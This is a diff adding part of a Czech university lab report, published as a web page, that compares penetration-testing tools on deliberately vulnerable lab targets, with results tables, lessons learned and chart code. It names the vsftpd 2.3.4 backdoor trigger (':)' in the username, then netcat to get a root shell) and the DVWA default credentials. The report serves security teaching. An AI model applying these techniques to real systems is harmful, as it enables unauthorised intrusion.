+                                <td class="p-3.5 font-mono">11,25 s / 16,15 s / 170,27 s</td>
+                                <td class="p-3.5">1 / 1 / 23 otevřených portů, přesná identifikace verzí (<code>vsftpd 2.3.4</code>)</td>
+                                <td class="p-3.5"><span class="px-2 py-0.5 rounded bg-emerald-500/15 text-emerald-400 text-xs font-medium">Nízký (bez výpadků)</span></td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40">
+                                <td class="p-3.5 font-bold text-rose-400">Nikto</td>
+                                <td class="p-3.5">Web server misconfig & signatury</td>
+                                <td class="p-3.5">DVWA & Juice Shop (512 MB)</td>
+                                <td class="p-3.5 font-mono">9 s (DVWA) / 97–301 s (JS)</td>
+                                <td class="p-3.5">14 nálezů na DVWA (CWE-548, hlavičky); 4–10 nálezů na Juice Shopu</td>
+                                <td class="p-3.5"><span class="px-2 py-0.5 rounded bg-rose-500/15 text-rose-400 text-xs font-medium">Kritický (OOM Kill bez -Pause)</span></td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40">
+                                <td class="p-3.5 font-bold text-indigo-400">OWASP ZAP</td>
+                                <td class="p-3.5">DAST crawling & web audit</td>
+                                <td class="p-3.5">DVWA & Juice Shop</td>
+                                <td class="p-3.5 font-mono">~2 min (DVWA) / ~20 min (JS)</td>
+                                <td class="p-3.5">12 unikátních typů alertů na DVWA (4 Medium, 5 Low, 3 Info), 0 FP</td>
+                                <td class="p-3.5"><span class="px-2 py-0.5 rounded bg-amber-500/15 text-amber-400 text-xs font-medium">Střední (nutno 1 vlákno a 6 GB RAM VM)</span></td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40">
+                                <td class="p-3.5 font-bold text-purple-400">Nuclei</td>
+                                <td class="p-3.5">Šablonová detekce CVE a chyb</td>
+                                <td class="p-3.5">DVWA / Juice Shop / Tomcat</td>
+                                <td class="p-3.5 font-mono">60 s / 13,7 s / 360 s</td>
+                                <td class="p-3.5"><strong>Critical:</strong> <code>dvwa-default-login</code>, High: <code>setup.php</code>; 0 nálezů na SPA</td>
+                                <td class="p-3.5"><span class="px-2 py-0.5 rounded bg-rose-500/15 text-rose-400 text-xs font-medium">Vysoký (CPU cíle až 97,6 %)</span></td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40">
+                                <td class="p-3.5 font-bold text-amber-400">SQLmap</td>
+                                <td class="p-3.5">Automatizovaná SQL Injection</td>
+                                <td class="p-3.5">DVWA (<code>/vulnerabilities/sqli/</code>)</td>
+                                <td class="p-3.5 font-mono">~12 s (182 req.)</td>
+                                <td class="p-3.5">Potvrzeny 4 techniky SQLi (Boolean, Error, Time, UNION), výpis DB <code>dvwa</code></td>
+                                <td class="p-3.5"><span class="px-2 py-0.5 rounded bg-emerald-500/15 text-emerald-400 text-xs font-medium">Nízký (cílený na 1 parametr)</span></td>
+                            </tr>
+                            <tr class="hover:bg-slate-800/40">
+                                <td class="p-3.5 font-bold text-emerald-400">Metasploit / Manual</td>
+                                <td class="p-3.5">Exploitace & získání shellu</td>
+                                <td class="p-3.5">Metasploitable 2 (<code>vsftpd 2.3.4</code>)</td>
+                                <td class="p-3.5 font-mono">&lt; 5 s (ručně)</td>
+                                <td class="p-3.5">MSF modul selhal (timing), manuální FTP <code>:)</code> + <code>nc</code> dal <code>uid=0(root)</code></td>
+                                <td class="p-3.5"><span class="px-2 py-0.5 rounded bg-rose-500/15 text-rose-400 text-xs font-medium">Kompromitace (plný root přístup)</span></td>
+                            </tr>
+                        </tbody>
+                    </table>
+                </div>
+            </div>
+        </section>
+
+        <!-- 7. VLASTNÍ NÁZOR, PROVOZNÍ ZKUŠENOSTI A PŘÍNOS -->
+        <section id="zkusenosti" class="space-y-6">
+            <div class="flex items-center gap-3">
+                <span class="w-8 h-8 rounded-lg bg-cyan-500/20 text-cyan-400 font-mono font-bold flex items-center justify-center text-sm border border-cyan-500/30">07</span>
+                <h2 class="text-2xl sm:text-3xl font-bold text-white">Vlastní názor, provozní zkušenosti a vlastní přínos</h2>
+            </div>
+
+            <div class="grid grid-cols-1 md:grid-cols-2 gap-6">
+                <div class="glass-card rounded-2xl p-6 space-y-2">
+                    <div class="text-rose-400 font-mono text-xs font-bold uppercase tracking-wider">Poznatek #1 • Dostupnost vs. Agresivita</div>
+                    <h3 class="text-lg font-bold text-white">Riziko neúmyslného DoS při agresivním skenování</h3>
+                    <p class="text-sm text-slate-300 leading-relaxed">
+                        Náš experiment s nástrojem Nikto proti kontejneru OWASP Juice Shop (omezenému na 512 MB RAM) názorně prokázal, že spuštění webového skeneru s výchozími parametry v reálném provozu může vést k vyčerpání paměti a pádu cílové aplikace (OOM Kill, Exit 137). V komerční praxi je proto nezbytné vždy regulovat rychlost požadavků (<code>-Pause</code>, omezení vláken) a mít definovaná okna pro testování.
+                    </p>
+                </div>
+
+                <div class="glass-card rounded-2xl p-6 space-y-2">
+                    <div class="text-emerald-400 font-mono text-xs font-bold uppercase tracking-wider">Poznatek #2 • Automatizace vs. Lidský faktor</div>
+                    <h3 class="text-lg font-bold text-white">Selhání automatického exploitu není důkazem bezpečnosti</h3>
+                    <p class="text-sm text-slate-300 leading-relaxed">
+                        Kdybychom se spolehli pouze na automatizovaný modul v Metasploitu, vyhodnotili bychom službu <code>vsftpd 2.3.4</code> jako nezranitelnou, protože modul opakovaně narážel na časování a interní stav portu v kontejneru. Pochopení principu zranitelnosti (trigger <code>:)</code> ve jménu uživatele) a ruční ověření přes Netcat vedlo k okamžitému získání <code>root</code> shellu. Automatizace tak nenahrazuje znalost protokolů.
+                    </p>
+                </div>
+
+                <div class="glass-card rounded-2xl p-6 space-y-2">
+                    <div class="text-purple-400 font-mono text-xs font-bold uppercase tracking-wider">Poznatek #3 • Architektura cílové aplikace</div>
+                    <h3 class="text-lg font-bold text-white">Odlišná úspěšnost nástrojů na PHP webu vs. SPA</h3>
+                    <p class="text-sm text-slate-300 leading-relaxed">
+                        Nuclei exceloval na klasickém PHP webu (DVWA), kde za jedinou minutu odhalil kritickou zranitelnost výchozího hesla (<code>admin/password</code>) i exponovaný instalační skript. Na moderní Angular SPA aplikaci (Juice Shop) však zcela selhal, protože bez renderování JavaScriptu a API schématu nemá šablona na co navázat.
+                    </p>
+                </div>
+
+                <div class="glass-card rounded-2xl p-6 space-y-2">
+                    <div class="text-cyan-400 font-mono text-xs font-bold uppercase tracking-wider">Poznatek #4 • Ladění laboratorního prostředí</div>
+                    <h3 class="text-lg font-bold text-white">Hardwarové a konfigurační limity nástrojů</h3>
+                    <p class="text-sm text-slate-300 leading-relaxed">
+                        Praktický provoz odhalil i nároky samotného útočného stroje: spuštění Java-based nástroje OWASP ZAP vyžadovalo navýšení RAM virtuálního stroje Kali Linuxu z 3,8 GB na <strong>6 GB</strong>, explicitní omezení haldy JVM (<code>-Xmx1024m</code>) a práci s absolutními cestami k reportům. Rovněž bylo nutné ošetřit dynamické přečíslování IP adres Docker kontejnerů po restartu stacku.
+                    </p>
+                </div>
+            </div>
+        </section>
+
+        <!-- 8. ZÁVĚR A REFERENCE -->
+        <section id="zaver" class="space-y-6">
+            <div class="flex items-center gap-3">
+                <span class="w-8 h-8 rounded-lg bg-cyan-500/20 text-cyan-400 font-mono font-bold flex items-center justify-center text-sm border border-cyan-500/30">08</span>
+                <h2 class="text-2xl sm:text-3xl font-bold text-white">Závěr a použité zdroje (Reference)</h2>
+            </div>
+
+            <div class="glass-card rounded-2xl p-6 sm:p-8 space-y-6">
+                <div>
+                    <h3 class="text-lg font-bold text-white mb-2">Závěrečné shrnutí</h3>
+                    <p class="text-sm sm:text-base text-slate-300 leading-relaxed">
+                        Provedené experimenty potvrdily, že žádný jednotlivý penetrační nástroj neposkytuje kompletní obraz o bezpečnosti testované infrastruktury. Optimální pracovní postup (workflow) vyžaduje kombinaci nástrojů napříč jednotlivými fázemi testu: rychlý a spolehlivý průzkum otevřených služeb pomocí <strong>Nmapu</strong>, následovaný šablonovým skenem známých zranitelností přes <strong>Nuclei</strong> a šetrně nakonfigurovaným hloubkovým auditem přes <strong>OWASP ZAP</strong> (případně <strong>Nikto</strong> s regulací rychlosti). Odhalené podezřelé vektory je poté nutné cíleně ověřit specializovanými nástroji typu <strong>SQLmap</strong> a manuální analýzou protokolů, čímž se eliminují falešně pozitivní i falešně negativní výsledky.
+                    </p>
+                </div>
+
+                <div class="pt-6 border-t border-slate-800">
+                    <h3 class="text-base font-bold text-white mb-3 flex items-center gap-2">
+                        <i class="fa-solid fa-book-bookmark text-cyan-400"></i>
+                        <span>Reference a literatura</span>
+                    </h3>
+                    <ol class="list-decimal list-inside space-y-2 text-xs sm:text-sm text-slate-300">
+                        <li>PTES Technical Guidelines. <em>The Penetration Testing Execution Standard (PTES)</em> [online]. Dostupné z: <a href="http://www.pentest-standard.org/" target="_blank" rel="noopener" class="text-cyan-400 hover:underline">http://www.pentest-standard.org/</a></li>
+                        <li>OWASP Foundation. <em>OWASP Web Security Testing Guide (WSTG) v4.2</em> [online]. Dostupné z: <a href="https://owasp.org/www-project-web-security-testing-guide/" target="_blank" rel="noopener" class="text-cyan-400 hover:underline">https://owasp.org/www-project-web-security-testing-guide/</a></li>
+                        <li>LYON, Gordon. <em>Nmap Network Scanning: The Official Nmap Project Guide to Network Discovery and Security Scanning</em>. Nmap Project, 2009. ISBN 978-0979958717. Dostupné z: <a href="https://nmap.org/book/" target="_blank" rel="noopener" class="text-cyan-400 hover:underline">https://nmap.org/book/</a></li>
+                        <li>OFFSEC. <em>Kali Linux Documentation & Toolset Overview</em> [online]. Dostupné z: <a href="https://www.kali.org/docs/" target="_blank" rel="noopener" class="text-cyan-400 hover:underline">https://www.kali.org/docs/</a></li>
+                        <li>PROJECTDISCOVERY. <em>Nuclei – Fast and Customizable Vulnerability Scanner Documentation</em> [online]. Dostupné z: <a href="https://docs.projectdiscovery.io/tools/nuclei/" target="_blank" rel="noopener" class="text-cyan-400 hover:underline">https://docs.projectdiscovery.io/tools/nuclei/</a></li>
+                        <li>OWASP ZAP Team. <em>Zed Attack Proxy (ZAP) 2.17 User Guide</em> [online]. Dostupné z: <a href="https://www.zaproxy.org/docs/" target="_blank" rel="noopener" class="text-cyan-400 hover:underline">https://www.zaproxy.org/docs/</a></li>
+                        <li>NIST National Vulnerability Database. <em>CVE-2011-2523 Detail (vsftpd 2.3.4 Backdoor Command Execution)</em> [online]. Dostupné z: <a href="https://nvd.nist.gov/vuln/detail/CVE-2011-2523" target="_blank" rel="noopener" class="text-cyan-400 hover:underline">https://nvd.nist.gov/vuln/detail/CVE-2011-2523</a></li>
+                    </ol>
+                </div>
+            </div>
+        </section>
+
+    </main>
+
+    <!-- Patička -->
+    <footer class="border-t border-slate-800/80 bg-cyber-900/80 py-8 mt-12">
+        <div class="max-w-7xl mx-auto px-4 sm:px-6 lg:px-8 flex flex-col sm:flex-row items-center justify-between gap-4 text-xs text-slate-400">
+            <div>
+                <strong class="text-slate-200">VŠB – Technická univerzita Ostrava</strong> • Fakulta elektrotechniky a informatiky • Katedra telekomunikační techniky
+            </div>
+            <div>
+                Předmět: Základy bezpečnosti v komunikacích (ZBVK) • Autoři: Pavel Strakoš & Jan Zapletal (ZAP0127)
+            </div>
+        </div>
+    </footer>
+
+    <!-- JavaScript pro grafy, filtrování, kopírování a přepínání motivu -->
+    <script>
+        // 1. Kopírování kódu do schránky (kompatibilní s iframe i moderními prohlížeči)
+        function copyCode(elementId) {
+            const codeEl = document.getElementById(elementId);
+            if (!codeEl) return;
+            const text = codeEl.innerText;
+
+            const textarea = document.createElement('textarea');
+            textarea.value = text;
+            textarea.style.position = 'fixed';
+            textarea.style.opacity = '0';
+            document.body.appendChild(textarea);
+            textarea.select();
+            try {
+                document.execCommand('copy');
+                showToast();
+            } catch (err) {
+                console.error('Chyba při kopírování:', err);
+            }
+            document.body.removeChild(textarea);
+        }
+
+        function showToast() {
+            const toast = document.getElementById('copyToast');
+            toast.classList.remove('hidden');
+            toast.classList.add('flex');
+            setTimeout(() => {
+                toast.classList.add('hidden');
+                toast.classList.remove('flex');
+            }, 2500);
+        }
+
+        // 2. Mobilní menu
+        function toggleMobileMenu() {
+            const menu = document.getElementById('mobileMenu');
+            menu.classList.toggle('hidden');
+        }
+
+        // 3. Filtrování karet nástrojů
+        function filterTools(category) {
+            const cards = document.querySelectorAll('.tool-card');
+            const tabs = document.querySelectorAll('.tool-tab');
+
+            tabs.forEach(tab => {
+                tab.classList.remove('bg-cyan-500', 'text-slate-950');
+                tab.classList.add('bg-slate-800', 'text-slate-300');
+            });
+            event.currentTarget.classList.remove('bg-slate-800', 'text-slate-300');
+            event.currentTarget.classList.add('bg-cyan-500', 'text-slate-950');
+
+            cards.forEach(card => {
+                if (category === 'all' || card.dataset.tool === category) {
+                    card.style.display = 'block';
+                } else {
+                    card.style.display = 'none';
+                }
+            });
+        }
+
+        // 4. Přepínání světlého a tmavého tématu s detekcí prefers-color-scheme
+        let isLightMode = window.matchMedia && window.matchMedia('(prefers-color-scheme: light)').matches;
+        let timeChartInstance = null;
+        let loadChartInstance = null;
+        let zapChartInstance = null;
+
+        function applyTheme() {
+            const body = document.body;
+            const icon = document.getElementById('themeIcon');
+
+            if (isLightMode) {
+                body.classList.add('light-mode');
+                icon.classList.remove('fa-sun', 'text-amber-400');
+                icon.classList.add('fa-moon', 'text-slate-800');
+            } else {
+                body.classList.remove('light-mode');
+                icon.classList.add('fa-sun', 'text-amber-400');
+                icon.classList.remove('fa-moon', 'text-slate-800');
+            }
+            renderCharts();
+        }
+
+        function toggleTheme() {
+            isLightMode = !isLightMode;
+            applyTheme();
+        }
+
+        // 5. Vykreslení a aktualizace grafů Chart.js
+        function renderCharts() {
+            const textColor = isLightMode ? '#0f172a' : '#cbd5e1';
+            const gridColor = isLightMode ? 'rgba(100, 116, 139, 0.25)' : 'rgba(51, 65, 85, 0.5)';
+
+            if (timeChartInstance) timeChartInstance.destroy();
+            if (loadChartInstance) loadChartInstance.destroy();
+            if (zapChartInstance) zapChartInstance.destroy();
+
+            // Graf 1: Časy běhu nástrojů
+            const ctxTime = document.getElementById('timeChart').getContext('2d');
+            timeChartInstance = new Chart(ctxTime, {
+                type: 'bar',
+                data: {
+                    labels: [
+                        'Nikto (DVWA)',
+                        'Nmap 65k (DVWA)',
+                        'SQLmap (DVWA)',
+                        'Nmap 65k (JS)',
+                        'Nuclei (DVWA)',
+                        'Nikto OOM pád (JS)',
+                        'Nikto -Pause 1 (JS)',
+                        'Nmap (Metasploit.)',
+                        'Nikto -Pause 0.5 (JS)'
+                    ],
+                    datasets: [{
+                        label: 'Doba běhu (s)',
+                        data: [9, 11.25, 12, 16.15, 60, 97, 122, 170.27, 301],
+                        backgroundColor: [
+                            'rgba(16, 185, 129, 0.85)',
+                            'rgba(6, 182, 212, 0.85)',
+                            'rgba(245, 158, 11, 0.85)',
+                            'rgba(6, 182, 212, 0.85)',
+                            'rgba(168, 85, 247, 0.85)',
+                            'rgba(244, 63, 94, 0.9)',
+                            'rgba(217, 119, 6, 0.85)',
+                            'rgba(59, 130, 246, 0.85)',
+                            'rgba(5, 150, 105, 0.85)'
+                        ],
+                        borderRadius: 6
+                    }]
+                },
+                options: {
+                    indexAxis: 'y',
+                    responsive: true,
+                    maintainAspectRatio: false,
+                    plugins: {
+                        legend: { display: false },
+                        tooltip: {
+                            callbacks: {
+                                label: (ctx) => ` Čas: ${ctx.raw} s`
+                            }
+                        }
+                    },
+                    scales: {
+                        x: {
+                            ticks: { color: textColor, font: { family: 'JetBrains Mono', size: 11, weight: '600' } },
+                            grid: { color: gridColor }
+                        },
+                        y: {
+                            ticks: { color: textColor, font: { family: 'Inter', size: 11, weight: '500' } },
+                            grid: { display: false }
+                        }
+                    }
+                }
+            });
+
+            // Graf 2: Zátěž CPU podle docker stats
+            const ctxLoad = document.getElementById('loadChart').getContext('2d');
+            loadChartInstance = new Chart(ctxLoad, {
+                type: 'bar',
+                data: {
+                    labels: ['Metasploitable 2', 'DVWA', 'Juice Shop'],
+                    datasets: [
+                        {
+                            label: 'CPU před skenem (%)',
+                            data: [0.54, 0.06, 0.11],
+                            backgroundColor: 'rgba(8, 145, 178, 0.85)',
+                            borderRadius: 6
+                        },
+                        {
+                            label: 'CPU během skenu Nuclei (%)',
+                            data: [97.63, 0.06, 0.11],
+                            backgroundColor: 'rgba(225, 29, 72, 0.85)',
+                            borderRadius: 6
+                        }
+                    ]
+                },
+                options: {
+                    responsive: true,
+                    maintainAspectRatio: false,
+                    plugins: {
+                        legend: {
+                            labels: { color: textColor, font: { family: 'Inter', size: 11, weight: '600' } }
+                        },
+                        tooltip: {
+                            callbacks: {
+                                label: (ctx) => ` ${ctx.dataset.label}: ${ctx.raw} %`
+                            }
+                        }
+                    },
+                    scales: {
+                        x: {
+                            ticks: { color: textColor, font: { family: 'Inter', size: 11, weight: '600' } },
+                            grid: { display: false }
+                        },
+                        y: {
+                            beginAtZero: true,
+                            max: 105,
+                            ticks: {
+                                color: textColor,
+                                font: { family: 'JetBrains Mono', size: 11, weight: '600' },
+                                callback: (val) => val + ' %'
+                            },
+                            grid: { color: gridColor }
+                        }
+                    }
+                }
+            });
+
+            // Graf 3: Rozložení alertů OWASP ZAP na DVWA
+            const ctxZap = document.getElementById('zapChart').getContext('2d');
+            zapChartInstance = new Chart(ctxZap, {
+                type: 'doughnut',
+                data: {
+                    labels: ['High (0)', 'Medium (4)', 'Low (5)', 'Informational (3)'],
+                    datasets: [{
+                        data: [0, 4, 5, 3],
+                        backgroundColor: [
+                            'rgba(225, 29, 72, 0.85)',
+                            'rgba(245, 158, 11, 0.85)',
+                            'rgba(59, 130, 246, 0.85)',
+                            'rgba(100, 116, 139, 0.85)'
+                        ],
+                        borderColor: isLightMode ? '#ffffff' : '#0f172a',
+                        borderWidth: 2
+                    }]
+                },
+                options: {
+                    responsive: true,
+                    maintainAspectRatio: false,
+                    plugins: {
+                        legend: {
+                            position: 'bottom',
+                            labels: { color: textColor, font: { family: 'Inter', size: 11, weight: '600' }, padding: 14 }
+                        }
+                    }
+                }
+            });
+        }
+
+        // Inicializace po načtení stránky
+        window.addEventListener('DOMContentLoaded', applyTheme);
+    </script>
+</body>
+</html>
